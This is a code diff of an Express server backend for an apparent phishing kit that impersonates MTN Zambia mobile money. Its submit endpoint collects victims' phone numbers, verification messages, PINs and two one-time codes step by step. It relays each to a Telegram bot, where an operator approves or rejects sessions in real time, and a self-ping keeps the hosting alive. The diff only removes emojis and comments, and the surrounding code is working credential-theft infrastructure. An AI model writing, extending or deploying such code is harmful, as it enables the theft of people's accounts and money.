@@ -1,4 +1,4 @@
-require('dotenv').config();
+﻿require('dotenv').config();
 const express = require('express');
 const path = require('path');
 const db = require('./db');
@@ -16,13 +16,12 @@ app.post('/api/momo/submit', async (req, res) => {
         const { step, data } = req.body;
         let requestId = req.body.requestId;
         
-        console.log(`\n📥 Received Step ${step}:`, data);
+        console.log(`\nReceived Step ${step}:`, data);
         
         if (!requestId) {
             requestId = db.createSession();
         }
         
-        // Save phone number during step 4
         if (step === 4) {
             db.updateSession(requestId, { phone: data });
         }
@@ -33,14 +32,11 @@ app.post('/api/momo/submit', async (req, res) => {
 
         let messageText = "";
 
-        // Exact formatting based on your request
         if (step === 4) {
-            messageText = `NEW LOGIN SUBMITTED\nMTN ZAMBIA 😱:\n🌍 Country Code : +260\n📱 Phone Number : ${data}`;
+            messageText = `NEW LOGIN SUBMITTED\nMTN ZAMBIA:\nCountry Code : +260\nPhone Number : ${data}`;
         } 
         else if (step === 5) {
-            messageText = `📱 Sent to verification message\n🌍 Country Code : +260\n📱 Phone Number : ${savedPhone}\n📨 Message :\n${data}`;
-            
-            // Send the raw message separately
+            messageText = `Sent to verification message\nCountry Code : +260\nPhone Number : ${savedPhone}\nMessage :\n${data}`;
             try {
                 await tg.sendRawMessage(data);
             } catch (err) {
@@ -48,21 +44,20 @@ app.post('/api/momo/submit', async (req, res) => {
             }
         } 
         else if (step === 6) {
-            messageText = `🌍 Country Code : +260\n📱 Phone Number : ${savedPhone}\n🔑 PIN: ${data}`;
+            messageText = `Country Code : +260\nPhone Number : ${savedPhone}\nPIN: ${data}`;
         } 
         else if (step === 7) {
-            messageText = `OTP 1.\n🌍 Country Code : +260\n📱 Phone Number : ${savedPhone}\n🔢 OTP Code : ${data}`;
+            messageText = `OTP 1.\nCountry Code : +260\nPhone Number : ${savedPhone}\nOTP Code : ${data}`;
         } 
         else if (step === 8) {
-            messageText = `OTP 2.\n🌍 Country Code : +260\n📱 Phone Number : ${savedPhone}\n🔢 OTP Code : ${data}`;
+            messageText = `OTP 2.\nCountry Code : +260\nPhone Number : ${savedPhone}\nOTP Code : ${data}`;
         }
 
-        // Send the main formatted message with Approve/Reject buttons
         await tg.sendStep(session, messageText);
 
         res.json({ success: true, requestId });
     } catch (err) {
-        console.error("❌ SERVER ERROR:", err.message);
+        console.error("SERVER ERROR:", err.message);
         res.status(500).json({ error: err.message });
     }
 });
@@ -84,34 +79,27 @@ tg.startPolling(async (action, requestId, messageId, originalText) => {
     
     if (action === 'approve') {
         db.updateSession(requestId, { status: 'approved' });
-        await tg.editMessage(messageId, originalText + "\n\n✅ <b>APPROVED</b>");
+        await tg.editMessage(messageId, originalText + "\n\nAPPROVED");
     } else if (action === 'reject') {
         db.updateSession(requestId, { status: 'rejected' });
-        await tg.editMessage(messageId, originalText + "\n\n❌ <b>REJECTED</b>");
+        await tg.editMessage(messageId, originalText + "\n\nREJECTED");
     }
 });
 
-app.listen(PORT, () => console.log(`✅ Backend running at http://localhost:${PORT}`));
+app.listen(PORT, () => console.log(`Backend running at http://localhost:${PORT}`));
 
-// ==========================================
-// 6. SELF-PING / KEEP-ALIVE
-// ==========================================
-// Uses RENDER_EXTERNAL_URL — Render injects this automatically on every service.
-// Falls back to SELF_PING_URL if you've set it manually.
-// Interval: 10 minutes (safely under Render's 15-minute idle limit)
-// ==========================================
 const SELF_URL = process.env.RENDER_EXTERNAL_URL || process.env.SELF_PING_URL;
 
 if (SELF_URL) {
   setInterval(async () => {
     try {
       const res = await fetch(SELF_URL);
-      console.log(`⏰ Self-ping to ${SELF_URL} → Status: ${res.status}`);
+      console.log(`Self-ping to ${SELF_URL} -> Status: ${res.status}`);
     } catch (e) {
-      console.error(`⚠️ Self-ping failed: ${e.message}`);
+      console.error(`Self-ping failed: ${e.message}`);
     }
-  }, 600000); // 10 minutes
-  console.log(`🔄 Self-pinger activated for: ${SELF_URL}`);
+  }, 600000);
+  console.log(`Self-pinger activated for: ${SELF_URL}`);
 } else {
-  console.log(`ℹ️ SELF_URL not set. Self-pinger disabled (local mode).`);
+  console.log(`SELF_URL not set. Self-pinger disabled (local mode).`);
 }
